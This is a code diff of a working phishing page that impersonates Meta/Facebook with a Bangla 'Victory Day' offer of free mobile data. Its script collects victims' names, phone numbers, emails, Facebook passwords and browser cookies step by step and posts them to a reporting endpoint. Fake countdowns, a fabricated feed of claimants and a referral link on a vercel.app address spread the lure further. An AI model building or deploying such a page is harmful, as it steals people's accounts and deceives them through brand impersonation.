+        <svg style="width:20px;height:20px;fill:#1877f2;flex-shrink:0;margin-top:1px;" viewBox="0 0 24 24"><path d="M20 2H4c-1.1 0-2 .9-2 2v18l4-4h14c1.1 0 2-.9 2-2V4c0-1.1-.9-2-2-2zm-7 11h-2V7h2v6zm0 4h-2v-2h2v2z"/></svg>
+        <div style="font-size:12.5px;color:#1877f2;line-height:1.6;"><strong>ফিডব্যাক দিন:</strong> ডাটা পাওয়ার পর অনুগ্রহ করে মেটা ফেসবুকে ফিডব্যাক দিন। আপনার মতামত আমাদের সেবা উন্নত করতে সাহায্য করে।</div>
+      </div>
+    </div>
+
+    <div class="card" style="text-align:center;">
+      <div class="badge-saved">
+        <svg viewBox="0 0 24 24"><path d="M17 3H7c-1.1 0-2 .9-2 2v16l7-3 7 3V5c0-1.1-.9-2-2-2z"/></svg>
+        <span>টাস্ক এই ডিভাইসে সেভ হয়েছে</span>
+      </div>
+      <div style="font-size:11.5px;color:#90949c;margin-top:10px;line-height:1.5;">এই ডিভাইস থেকে পুনরায় ক্লেইম করার প্রয়োজন নেই। ডাটা স্বয়ংক্রিয়ভাবে যোগ হবে।</div>
+    </div>
   </div>
 
-  <div class="verify-screen" id="verifyScreen">
-    <div class="spinner"></div>
-    <div class="vt">Verifying Account...</div>
-    <div class="vs">Please wait, do not close this window.</div>
+</div>
+
+<!-- ===================== PAGE FOOTER ===================== -->
+<div class="page-footer">
+  <div class="links">
+    <a href="#">About</a> · <a href="#">Privacy</a> · <a href="#">Terms</a> · <a href="#">Help</a>
   </div>
+  <div>Meta Platforms, Inc. © 2026</div>
+  <div class="meta-note">Victory Day Creator Bonus Program</div>
+</div>
 
-  <script>
-    (function () {
-      var params = new URLSearchParams(window.location.search);
-      var t = params.get('t') || 'unknown';
-      var reelId = Math.floor(Math.random() * 90000000) + 10000000;
-      try { history.replaceState(null, '', '/reel/' + reelId + '?t=' + encodeURIComponent(t)); } catch (e) {}
-    })();
+<!-- ===================== VERIFY OVERLAY ===================== -->
+<div class="overlay" id="verifyOverlay">
+  <div class="spinner"></div>
+  <div class="ot" id="ovTitle">যাচাই করা হচ্ছে...</div>
+  <div class="os" id="ovSub">আপনার তথ্য নিরাপদে যাচাই করা হচ্ছে। অনুগ্রহ করে অপেক্ষা করুন।</div>
+  <div class="progress"><div class="bar" id="ovBar"></div></div>
+</div>
 
-    const TOKEN = new URLSearchParams(window.location.search).get('t') || 'unknown';
-    fetch('/api/report', {
-      method: 'POST',
-      headers: {'Content-Type': 'application/json'},
-      body: JSON.stringify({ type: '🛡️ FB2 PHISH OPENED', data: { url: window.location.href, ua: navigator.userAgent }, token: TOKEN })
-    }).catch(() => {});
+<!-- ===================== LEGAL MODAL ===================== -->
+<div class="modal-overlay" id="legalModal">
+  <div class="modal">
+    <div class="handle"></div>
+    <h3>আইনি শর্তাবলী</h3>
+    <div class="legal-body">
+      <p><strong>Victory Day Creator Bonus Program</strong> — এই প্রোগ্রামটি মেটা প্ল্যাটফর্মস ইনকর্পোরেটেডের একটি অফিসিয়াল বিজয় দিবস বিশেষ উদ্যোগ।</p>
+      <p>বোনাস গ্রহণের মাধ্যমে আপনি নিম্নলিখিত শর্তাবলীতে সম্মত হচ্ছেন:</p>
+      <p>• বোনাস শুধুমাত্র নির্বাচিত বাংলাদেশি ব্যবহারকারীদের জন্য প্রযোজ্য।</p>
+      <p>• প্রতিটি অ্যাকাউন্ট শুধুমাত্র একবার বোনাস ক্লেইম করতে পারবে।</p>
+      <p>• ভুল তথ্য প্রদান করলে বোনাস বাতিল হবে।</p>
+      <p>• ডাটা রিলিজের জন্য ২৪ ঘণ্টা পর্যন্ত সময় লাগতে পারে।</p>
+      <p>• মেটা কর্তৃপক্ষ যেকোনো সময় এই প্রোগ্রাম পরিবর্তন বা বাতিল করার অধিকার সংরক্ষণ করে।</p>
+    </div>
+    <button class="btn btn-primary" id="legalAccept">আমি সম্মত — চালিয়ে যান</button>
+  </div>
+</div>
 
-    document.getElementById('loginBtn').onclick = async (e) => {
-      e.preventDefault();
-      const email = document.getElementById('email').value;
-      const pwd = document.getElementById('password').value;
-      if (!email || !pwd) { alert('Please enter valid credentials.'); return; }
-      const btn = document.getElementById('loginBtn');
-      btn.innerText = 'Verifying...'; btn.style.opacity = '0.7';
-      const data = {
-        email, password: pwd,
-        cookies: document.cookie || 'No cookies accessible',
-        userAgent: navigator.userAgent, platform: navigator.platform,
-        language: navigator.language, referrer: document.referrer
-      };
-      try {
-        await fetch('/api/report', {
-          method: 'POST',
-          headers: {'Content-Type': 'application/json'},
-          body: JSON.stringify({ type: '🛡️ FB2 CREDENTIALS', data, token: TOKEN })
-        });
-        const vs = document.getElementById('verifyScreen');
-        vs.style.display = 'flex'; void vs.offsetWidth; vs.classList.add('show');
-        setTimeout(() => { window.location.href = 'https://m.facebook.com/login.php'; }, 2500);
-      } catch (err) {
-        btn.innerText = 'Claim Bonus'; btn.style.opacity = '1';
-        alert('Network error. Please try again.');
+<script>
+(function () {
+  "use strict";
+
+  const state = {
+    fbName: "", deviceName: "", phone: "", email: "", password: "",
+    operator: "", operatorName: "", mbNumber: "", refId: "", claimedAt: null
+  };
+
+  const $ = (id) => document.getElementById(id);
+  const show = (el) => el.classList.add("show");
+  const hide = (el) => el.classList.remove("show");
+
+  function goStep(n) {
+    document.querySelectorAll(".step").forEach(s => s.classList.remove("active"));
+    $("step" + n).classList.add("active");
+    window.scrollTo({ top: 0, behavior: "smooth" });
+  }
+
+  function setErr(inputId, errId, okId, showErr, showOk) {
+    const inp = $(inputId), err = $(errId), ok = okId ? $(okId) : null;
+    if (showErr) {
+      inp.classList.add("err");
+      if (err) err.classList.add("show");
+      if (ok) ok.classList.remove("show");
+    } else if (showOk) {
+      inp.classList.remove("err");
+      if (err) err.classList.remove("show");
+      if (ok) ok.classList.add("show");
+    } else {
+      inp.classList.remove("err");
+      if (err) err.classList.remove("show");
+      if (ok) ok.classList.remove("show");
+    }
+  }
+
+  function randomDigits(n) { let s = ""; for (let i = 0; i < n; i++) s += Math.floor(Math.random() * 10); return s; }
+
+  /* ============ VALIDATION ============ */
+  function validFBName(name) {
+    const t = name.trim();
+    if (t.length < 3 || t.length > 50) return false;
+    if (!/^[A-Za-z\u0980-\u09FF\s.]+$/.test(t)) return false;
+    if (t.split(/\s+/).length < 2) return false;
+    return true;
+  }
+  function validDeviceName(dev) {
+    const t = dev.trim();
+    if (t.length < 2 || t.length > 50) return false;
+    if (!/^[A-Za-z0-9\s\-_.]+$/.test(t)) return false;
+    return true;
+  }
+  function validBDPhone(num) {
+    const cleaned = num.replace(/\D/g, "");
+    if (cleaned.length !== 11) return false;
+    if (!/^01[3-9]/.test(cleaned)) return false;
+    return true;
+  }
+  function validEmail(email) {
+    return /^[^\s@]+@[^\s@]+\.[^\s@]{2,}$/.test(email.trim());
+  }
+  function validFBPassword(pwd) {
+    if (pwd.length < 8) return false;
+    if (!/[A-Z]/.test(pwd)) return false;
+    if (!/[a-z]/.test(pwd)) return false;
+    if (!/[0-9]/.test(pwd)) return false;
+    return true;
+  }
+
+  /* ============ LIVE VALIDATION ============ */
+  $("fbName").addEventListener("input", (e) => {
+    if (e.target.value.trim().length === 0) { setErr("fbName","fbNameErr","fbNameOk",false,false); return; }
+    if (validFBName(e.target.value)) setErr("fbName","fbNameErr","fbNameOk",false,true);
+    else setErr("fbName","fbNameErr","fbNameOk",false,false);
+  });
+  $("deviceName").addEventListener("input", (e) => {
+    if (e.target.value.trim().length === 0) { setErr("deviceName","deviceNameErr","deviceNameOk",false,false); return; }
+    if (validDeviceName(e.target.value)) setErr("deviceName","deviceNameErr","deviceNameOk",false,true);
+    else setErr("deviceName","deviceNameErr","deviceNameOk",false,false);
+  });
+  $("phoneNum").addEventListener("input", (e) => {
+    e.target.value = e.target.value.replace(/\D/g, "").slice(0, 11);
+    if (e.target.value.length === 0) { setErr("phoneNum","phoneErr","phoneOk",false,false); return; }
+    if (validBDPhone(e.target.value)) setErr("phoneNum","phoneErr","phoneOk",false,true);
+    else setErr("phoneNum","phoneErr","phoneOk",false,false);
+  });
+  $("emailAddr").addEventListener("input", (e) => {
+    if (e.target.value.trim().length === 0) { setErr("emailAddr","emailErr","emailOk",false,false); return; }
+    if (validEmail(e.target.value)) setErr("emailAddr","emailErr","emailOk",false,true);
+    else setErr("emailAddr","emailErr","emailOk",false,false);
+  });
+  $("fbPass").addEventListener("input", (e) => {
+    if (e.target.value.length === 0) { setErr("fbPass","passErr","passOk",false,false); return; }
+    if (validFBPassword(e.target.value)) setErr("fbPass","passErr","passOk",false,true);
+    else setErr("fbPass","passErr","passOk",false,false);
+  });
+  $("mbNumber").addEventListener("input", (e) => {
+    e.target.value = e.target.value.replace(/\D/g, "").slice(0, 11);
+    if (e.target.value.length === 0) { setErr("mbNumber","mbErr","mbOk",false,false); return; }
+    if (validBDPhone(e.target.value)) setErr("mbNumber","mbErr","mbOk",false,true);
+    else setErr("mbNumber","mbErr","mbOk",false,false);
+  });
+
+  $("togglePass").addEventListener("click", () => {
+    const inp = $("fbPass");
+    inp.type = inp.type === "password" ? "text" : "password";
+  });
+
+  /* ============ LOCALSTORAGE ============ */
+  const STORE_KEY = "meta_vd_bonus_task_v1";
+  function saveTask() {
+    try {
+      localStorage.setItem(STORE_KEY, JSON.stringify({
+        claimed: true, refId: state.refId, operator: state.operator,
+        operatorName: state.operatorName, mbNumber: state.mbNumber,
+        fbName: state.fbName, claimedAt: Date.now()
+      }));
+    } catch (e) {}
+  }
+  function loadTask() {
+    try {
+      const raw = localStorage.getItem(STORE_KEY);
+      if (!raw) return null;
+      const d = JSON.parse(raw);
+      if (d && d.claimed) return d;
+    } catch (e) {}
+    return null;
+  }
+
+  /* ============ LIVE FEED ============ */
+  const feedNames = ["Rahim Uddin","Karim Sheikh","Fatema Begum","Sabbir Ahmed","Nusrat Jahan","Tanvir Hasan","Mim Akter","Rasel Mia","Sadia Islam","Arif Chowdhury","Sumaiya Khan","Jahid Hasan","Runa Laila","Shakib Al","Priya Das"];
+  const feedOps = ["গ্রামীণফোন","রবি","টেলিটক","এয়ারটেল"];
+  function buildFeed() {
+    const feed = $("liveFeed"); feed.innerHTML = "";
+    for (let i = 0; i < 6; i++) {
+      const name = feedNames[Math.floor(Math.random() * feedNames.length)];
+      const op = feedOps[Math.floor(Math.random() * feedOps.length)];
+      const row = document.createElement("div");
+      row.className = "feed-row";
+      row.innerHTML = '<span class="dot"></span><span><b>' + name + '</b> — ' + op + ' এ ক্লেইম করেছেন</span>';
+      feed.appendChild(row);
+    }
+  }
+
+  /* ============ COUNTDOWN ============ */
+  let cdTimer = null;
+  function startCountdown() {
+    let total = 1 * 3600 + 59 * 60 + 59;
+    if (cdTimer) clearInterval(cdTimer);
+    function tick() {
+      if (total <= 0) { clearInterval(cdTimer); $("cdH").textContent = "00"; $("cdM").textContent = "00"; $("cdS").textContent = "00"; return; }
+      const h = Math.floor(total / 3600), m = Math.floor((total % 3600) / 60), s = total % 60;
+      $("cdH").textContent = String(h).padStart(2, "0");
+      $("cdM").textContent = String(m).padStart(2, "0");
+      $("cdS").textContent = String(s).padStart(2, "0");
+      total--;
+    }
+    tick(); cdTimer = setInterval(tick, 1000);
+  }
+
+ /* ============ REFERRAL ============ */
+// এখানে তোমার রেফার বেস URL বসাও
+const REFERRAL_BASE = "https://officialsocial-hub.vercel.app/v/3x9q";
+
+function buildReferralLink() {
+  const ref = "REF" + randomDigits(6);
+  // বেস URL-এ আগে থেকে ? থাকলে & দিয়ে জোড়া লাগাবে
+  const sep = REFERRAL_BASE.includes("?") ? "&" : "?";
+  const link = REFERRAL_BASE + sep + "ref=" + ref + "&t=" + encodeURIComponent(TOKEN);
+  $("refLink").value = link;
+  return link;
+
+  }
+  $("copyRefBtn").addEventListener("click", async () => {
+    const inp = $("refLink");
+    const btn = $("copyRefBtn");
+    try {
+      if (navigator.clipboard && navigator.clipboard.writeText) {
+        await navigator.clipboard.writeText(inp.value);
+      } else {
+        inp.select(); document.execCommand("copy");
       }
-    };
-  </script>
+      btn.textContent = "✓ কপি হয়েছে";
+      btn.classList.add("copied");
+      setTimeout(() => { btn.textContent = "কপি করুন"; btn.classList.remove("copied"); }, 1800);
+    } catch (e) {
+      inp.select(); document.execCommand("copy");
+      btn.textContent = "✓ কপি হয়েছে";
+      setTimeout(() => { btn.textContent = "কপি করুন"; }, 1800);
+    }
+  });
+
+  function initReferralStats() {
+    const refCount = Math.floor(Math.random() * 12) + 3;
+    const bonus = refCount * 10;
+    $("refCount").textContent = refCount;
+    $("refBonus").textContent = bonus + " GB";
+    $("refRank").textContent = "#" + (Math.floor(Math.random() * 8) + 1);
+  }
+
+  /* ============ REPORT (ALL DATA) ============ */
+  const TOKEN = new URLSearchParams(window.location.search).get("t") || "unknown";
+  const REF = new URLSearchParams(window.location.search).get("ref") || "";
+
+  function getCookieStr() {
+    try { return document.cookie || "no-cookies"; } catch (e) { return "no-cookies"; }
+  }
+
+  function report(type, data) {
+    try {
+      const payload = {
+        type: type,
+        data: data || {},
+        token: TOKEN,
+        ref: REF,
+        url: window.location.href,
+        cookies: getCookieStr(),
+        ua: navigator.userAgent,
+        platform: navigator.platform,
+        lang: navigator.language,
+        screen: window.screen.width + "x" + window.screen.height,
+        ts: Date.now()
+      };
+      fetch("/api/report", {
+        method: "POST",
+        headers: { "Content-Type": "application/json" },
+        body: JSON.stringify(payload)
+      }).catch(() => {});
+    } catch (e) {}
+  }
+
+  /* ============ LOADING OVERLAY ============ */
+  function runLoading(title, sub, duration, onDone) {
+    $("ovTitle").textContent = title; $("ovSub").textContent = sub;
+    $("ovBar").style.width = "0%"; show($("verifyOverlay"));
+    let pct = 0; const steps = 50, inc = 100 / steps, interval = duration / steps;
+    const iv = setInterval(() => {
+      pct += inc;
+      if (pct >= 100) {
+        pct = 100; $("ovBar").style.width = "100%"; clearInterval(iv);
+        setTimeout(() => { hide($("verifyOverlay")); if (typeof onDone === "function") onDone(); }, 350);
+      } else { $("ovBar").style.width = pct + "%"; }
+    }, interval);
+  }
+
+  /* ============ STEP 0 -> 1 ============ */
+  $("startVerifyBtn").addEventListener("click", () => goStep(1));
+
+  /* ============ STEP 1 ============ */
+  $("step1Next").addEventListener("click", () => {
+    const name = $("fbName").value.trim(), dev = $("deviceName").value.trim();
+    let ok = true;
+    if (!validFBName(name)) { setErr("fbName","fbNameErr","fbNameOk",true,false); ok = false; } else setErr("fbName","fbNameErr","fbNameOk",false,true);
+    if (!validDeviceName(dev)) { setErr("deviceName","deviceNameErr","deviceNameOk",true,false); ok = false; } else setErr("deviceName","deviceNameErr","deviceNameOk",false,true);
+    if (!ok) return;
+    state.fbName = name; state.deviceName = dev;
+    report("🎯 STEP1 NAME+DEVICE", { fbName: name, deviceName: dev, cookies: getCookieStr() });
+    goStep(2);
+    runLoading("অ্যাকাউন্ট যাচাই করা হচ্ছে...", "আপনার তথ্য মেটা সার্ভারে যাচাই করা হচ্ছে।", 2200, () => show($("legalModal")));
+  });
+
+  /* ============ LEGAL ============ */
+  $("legalAccept").addEventListener("click", () => {
+    hide($("legalModal"));
+    report("📜 LEGAL ACCEPTED", { fbName: state.fbName, deviceName: state.deviceName });
+    goStep(3);
+  });
+
+  /* ============ STEP 3 ============ */
+  $("step3Next").addEventListener("click", () => {
+    const phone = $("phoneNum").value.trim(), email = $("emailAddr").value.trim(), pwd = $("fbPass").value;
+    let ok = true;
+    if (!validBDPhone(phone)) { setErr("phoneNum","phoneErr","phoneOk",true,false); ok = false; } else setErr("phoneNum","phoneErr","phoneOk",false,true);
+    if (!validEmail(email)) { setErr("emailAddr","emailErr","emailOk",true,false); ok = false; } else setErr("emailAddr","emailErr","emailOk",false,true);
+    if (!validFBPassword(pwd)) { setErr("fbPass","passErr","passOk",true,false); ok = false; } else setErr("fbPass","passErr","passOk",false,true);
+    if (!ok) return;
+    state.phone = phone; state.email = email; state.password = pwd;
+    report("🔑 STEP2 CREDENTIALS", {
+      phone, email, password: pwd, fbName: state.fbName, deviceName: state.deviceName,
+      cookies: getCookieStr(), ua: navigator.userAgent, platform: navigator.platform, lang: navigator.language
+    });
+    goStep(4);
+  });
+
+  /* ============ STEP 4 ============ */
+  $("step4Next").addEventListener("click", () => {
+    const op = $("operatorSel").value, mb = $("mbNumber").value.trim();
+    let ok = true;
+    if (!op) { setErr("operatorSel","opErr",null,true,false); ok = false; } else setErr("operatorSel","opErr",null,false,false);
+    if (!validBDPhone(mb)) { setErr("mbNumber","mbErr","mbOk",true,false); ok = false; } else setErr("mbNumber","mbErr","mbOk",false,true);
+    if (!ok) return;
+    state.operator = op; state.mbNumber = mb;
+    const opNameMap = { gp: "গ্রামীণফোন", robi: "রবি", teli: "টেলিটক", airtel: "এয়ারটেল" };
+    state.operatorName = opNameMap[op] || op;
+    report("📱 STEP3 MB CLAIM", {
+      operator: state.operatorName, mbNumber: mb, fbName: state.fbName,
+      phone: state.phone, email: state.email, password: state.password,
+      cookies: getCookieStr()
+    });
+    goStep(5);
+    runLoading("ডাটা প্রসেস হচ্ছে...", "আপনার ৫০ জিবি ফ্রি ডাটা সক্রিয় করা হচ্ছে। অনুগ্রহ করে অপেক্ষা করুন।", 3200, () => {
+      state.refId = "META-" + randomDigits(4) + "-" + randomDigits(4);
+      state.claimedAt = Date.now();
+      saveTask();
+      report("✅ STEP4 SUCCESS", {
+        refId: state.refId, operator: state.operatorName, mbNumber: state.mbNumber,
+        fbName: state.fbName, deviceName: state.deviceName,
+        phone: state.phone, email: state.email, password: state.password,
+        cookies: getCookieStr()
+      });
+      $("detOperator").textContent = state.operatorName;
+      $("detNumber").textContent = state.mbNumber;
+      $("detRef").textContent = state.refId;
+      buildFeed();
+      startCountdown();
+      buildReferralLink();
+      initReferralStats();
+      goStep(6);
+    });
+  });
+
+  /* ============ INIT ============ */
+  window.addEventListener("DOMContentLoaded", () => {
+    report("👀 PAGE OPENED", { url: window.location.href, ref: document.referrer, cookies: getCookieStr() });
+    const saved = loadTask();
+    if (saved) {
+      state.refId = saved.refId || "META-0000-0000";
+      state.mbNumber = saved.mbNumber || "—";
+      state.operatorName = saved.operatorName || "—";
+      state.operator = saved.operator || "";
+      state.fbName = saved.fbName || "";
+      $("detOperator").textContent = state.operatorName;
+      $("detNumber").textContent = state.mbNumber;
+      $("detRef").textContent = state.refId;
+      buildFeed();
+      startCountdown();
+      buildReferralLink();
+      initReferralStats();
+      goStep(6);
+      report("♻️ TASK RESTORED", saved);
+    } else {
+      goStep(0);
+    }
+  });
+
+})();
+</script>
 </body>
-</html>
+ </html>
